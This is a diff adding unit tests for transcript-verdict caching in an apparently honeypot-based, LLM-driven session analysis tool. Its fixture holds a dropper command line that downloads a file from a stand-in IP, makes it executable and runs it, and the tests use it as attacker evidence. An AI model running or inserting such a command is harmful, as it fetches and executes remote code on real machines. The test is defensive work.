@@ -1302,6 +1302,103 @@ class OllamaContractTests(unittest.TestCase):
         self.assertTrue(all("fixture-secret" not in prompt for prompt in prompts))
 
 
+class TranscriptCacheTests(unittest.TestCase):
+    """#4252: a transcript already analysed reuses its verdict."""
+
+    DROPPER = ["cd /tmp", "wget http://198.51.100.7:4444/i;chmod 777 i;./i"]
+
+    def _analysis(self):
+        return SessionAnalysis(summary="A dropper downloaded and ran a payload.", intent="payload-deployment",
+                               mitre_attack=["T1105"], iocs=[], severity="high", confidence="high")
+
+    def _run(self, es, client, commands, cfg=None):
+        llm_worker = worker.LLMWorker(cfg or config(), es=es, model=client)
+        acc = worker.SessionAccumulator(session_id="sess-c", source_index="honeypot-v2-cowrie")
+        acc.commands = list(commands)
+        acc.command_count = len(commands)
+        with patch.object(worker.LLMWorker, "ready_sessions", return_value=[("state-c", acc)]):
+            completed = llm_worker.analyze_ready_sessions()
+        return llm_worker, completed, es.index.call_args_list[0].kwargs["document"]
+
+    def _client(self):
+        client = MagicMock()
+        client.model_digest.return_value = "a" * 64
+        client.analyze.return_value = (self._analysis(), {"prompt_tokens": 1000, "output_tokens": 160})
+        return client
+
+    def test_key_ignores_whitespace_but_not_evidence(self):
+        k = lambda cmds, auth=True, prompt="session-v5", digest="a" * 64: contracts.transcript_key(cmds, auth, prompt, digest)  # noqa: E731
+        base = k(["start", "wget http://198.51.100.7/i"])
+        self.assertEqual(base, k(["start ", "", "wget   http://198.51.100.7/i"]))
+        self.assertNotEqual(base, k(["start", "wget http://198.51.100.8/i"]), "a different C2 is different evidence")
+        self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], auth=False))
+        self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], prompt="session-v6"))
+        self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], digest="b" * 64))
+
+    def test_miss_calls_the_model_and_records_the_key(self):
+        es = MagicMock()
+        es.search.return_value = {"hits": {"hits": []}}
+        client = self._client()
+        w, completed, doc = self._run(es, client, self.DROPPER)
+        self.assertEqual(completed, 1)
+        client.analyze.assert_called_once()
+        self.assertFalse(doc["cache_hit"])
+        self.assertEqual(doc["reused_from"], "")
+        self.assertEqual(doc["transcript_key"],
+                         contracts.transcript_key(self.DROPPER, False, worker.SESSION_PROMPT_VERSION, "a" * 64))
+        query = es.search.call_args.kwargs["query"]["bool"]["filter"]
+        self.assertIn({"term": {"cache_hit": False}}, query, "only originals are reused")
+
+    def test_hit_reuses_the_verdict_without_a_model_call(self):
+        es = MagicMock()
+        es.search.return_value = {"hits": {"hits": [{"_source": {
+            "analysis_id": "orig-1", "@timestamp": "2026-12-01T10:00:00Z",
+            "summary": "A dropper downloaded and ran a payload.", "intent": "payload-deployment",
+            "mitre_attack": ["T1105"], "iocs": ["http://198.51.100.7:4444/i"], "severity": "high",
+            "model_severity": "high", "confidence": "high"}}]}}
+        client = self._client()
+        w, completed, doc = self._run(es, client, self.DROPPER)
+        self.assertEqual(completed, 1)
+        client.analyze.assert_not_called()
+        self.assertTrue(doc["cache_hit"])
+        self.assertEqual(doc["reused_from"], "orig-1")
+        self.assertEqual(doc["done_reason"], "cache")
+        self.assertEqual(doc["session_id"], "sess-c", "per-session fields stay this session's")
+        self.assertEqual(doc["iocs"], contracts.extract_iocs("\n".join(self.DROPPER)),
+                         "IOCs come from this session's transcript, not the cached one")
+        self.assertEqual(w.session_cache_hits, 1)
+        # second lookup of the same key in this process does not query ES again
+        es.search.reset_mock()
+        self.assertIsNotNone(w.cached_verdict(doc["transcript_key"]))
+        es.search.assert_not_called()
+
+    def test_disabled_cache_always_asks_the_model(self):
+        es = MagicMock()
+        client = self._client()
+        _, _, doc = self._run(es, client, self.DROPPER, cfg=config(transcript_cache_enabled=False))
+        es.search.assert_not_called()
+        client.analyze.assert_called_once()
+        self.assertFalse(doc["cache_hit"])
+
+    def test_lookup_failure_falls_back_to_the_model(self):
+        es = MagicMock()
+        es.search.side_effect = worker.ApiError("boom", meta=MagicMock(status=503), body={})
+        client = self._client()
+        _, completed, doc = self._run(es, client, self.DROPPER)
+        self.assertEqual(completed, 1)
+        client.analyze.assert_called_once()
+        self.assertFalse(doc["cache_hit"])
+
+    def test_mapping_carries_the_cache_fields_and_existing_index_learns_them(self):
+        props = worker.analysis_mapping()["mappings"]["properties"]
+        for field in ("transcript_key", "cache_hit", "reused_from"):
+            self.assertIn(field, props)
+        es = MagicMock()
+        es.indices.exists.return_value = True
+        worker.LLMWorker(config(), es=es, model=self._client()).ensure_indices()
+        es.indices.put_mapping.assert_called_once_with(index=worker.ANALYSIS_INDEX, properties=worker.CACHE_FIELDS)
+
+
 class PayloadSafetyTests(unittest.TestCase):
     def test_scanner_only_returns_regular_bounded_text(self):
         with tempfile.TemporaryDirectory() as directory:
